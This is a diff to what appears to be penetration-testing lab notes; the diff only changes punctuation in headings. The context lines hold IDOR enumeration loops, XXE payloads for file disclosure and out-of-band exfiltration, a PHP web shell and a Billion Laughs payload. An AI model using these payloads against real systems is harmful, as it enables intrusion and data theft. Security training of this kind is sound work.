@@ -62,7 +62,7 @@ curl -i -X OPTIONS http://SERVER_IP:PORT/                   # discover all accep
 # Safe fix -- LimitExcept (Apache), http-method-omission (Tomcat), add/remove (ASP.NET)
 ```
 
-### IDOR -- basic identification/encoding
+### IDOR - basic identification/encoding
 
 ```
 md5sum                                                        # MD5 hash a string (test candidate reference values)
@@ -71,7 +71,7 @@ echo -n 1 | md5sum                                            # test whether a p
 echo -n 1 | base64 -w 0 | md5sum                              # reproduce a client-side btoa(uid) -> MD5 chain (-w0 avoids newline)
 ```
 
-### IDOR -- mass enumeration (static/plain references)
+### IDOR - mass enumeration (static/plain references)
 
 ```
 curl -s "http://SERVER_IP:PORT/documents.php?uid=3" | grep "<li class='pure-tree_link'>"
@@ -86,7 +86,7 @@ for i in {1..10}; do
 done
 ```
 
-### IDOR -- mass enumeration (hashed references)
+### IDOR - mass enumeration (hashed references)
 
 ```
 for i in {1..10}; do echo -n $i | base64 -w 0 | md5sum | tr -d ' -'; done   # precompute hashes for a uid range
@@ -98,27 +98,27 @@ for i in {1..10}; do
 done
 ```
 
-### XXE -- basic entity confirmation
+### XXE - basic entity confirmation
 
 ```
 <!DOCTYPE email [ <!ENTITY company "Inlane Freight"> ]>                    # internal entity, confirm injection works
 &company;                                                                   # reference it in the reflected field
 ```
 
-### XXE -- local file disclosure
+### XXE - local file disclosure
 
 ```
 <!DOCTYPE email [ <!ENTITY company SYSTEM "file:///etc/passwd"> ]>         # read a local file
 <!DOCTYPE email [ <!ENTITY company SYSTEM "http://localhost/email.dtd"> ]> # reference an external entity via URL
 ```
 
-### XXE -- PHP source code disclosure (base64 filter)
+### XXE - PHP source code disclosure (base64 filter)
 
 ```
 <!DOCTYPE email [ <!ENTITY company SYSTEM "php://filter/convert.base64-encode/resource=index.php"> ]>
 ```
 
-### XXE -- CDATA + parameter entity source disclosure (any backend)
+### XXE - CDATA + parameter entity source disclosure (any backend)
 
 ```
 echo '<!ENTITY joined "%begin;%file;%end;">' > xxe.dtd && python3 -m http.server 8000
@@ -133,7 +133,7 @@ echo '<!ENTITY joined "%begin;%file;%end;">' > xxe.dtd && python3 -m http.server
 <email>&joined;</email>
 ```
 
-### XXE -- error-based exfiltration
+### XXE - error-based exfiltration
 
 ```
 # hosted xxe.dtd content:
@@ -147,7 +147,7 @@ echo '<!ENTITY joined "%begin;%file;%end;">' > xxe.dtd && python3 -m http.server
 ]>
 ```
 
-### XXE -- RCE
+### XXE - RCE
 
 ```
 echo '<?php system($_REQUEST["cmd"]);?>' > shell.php && sudo python3 -m http.server 80
@@ -155,7 +155,7 @@ echo '<?php system($_REQUEST["cmd"]);?>' > shell.php && sudo python3 -m http.ser
 # simple RCE output test (if expect module present and output visible): expect://id
 ```
 
-### XXE -- DoS (Billion Laughs, largely mitigated by modern parsers)
+### XXE - DoS (Billion Laughs, largely mitigated by modern parsers)
 
 ```
 <!DOCTYPE email [
@@ -165,7 +165,7 @@ echo '<?php system($_REQUEST["cmd"]);?>' > shell.php && sudo python3 -m http.ser
 ]>
 ```
 
-### XXE -- Blind / OOB exfiltration
+### XXE - Blind / OOB exfiltration
 
 ```
 <!ENTITY % file SYSTEM "php://filter/convert.base64-encode/resource=/etc/passwd">
@@ -176,7 +176,7 @@ echo '<?php system($_REQUEST["cmd"]);?>' > shell.php && sudo python3 -m http.ser
 php -S 0.0.0.0:8000
 ```
 
-### XXE -- automated (XXEinjector)
+### XXE - automated (XXEinjector)
 
 ```
 git clone https://github.com/enjoiz/XXEinjector.git
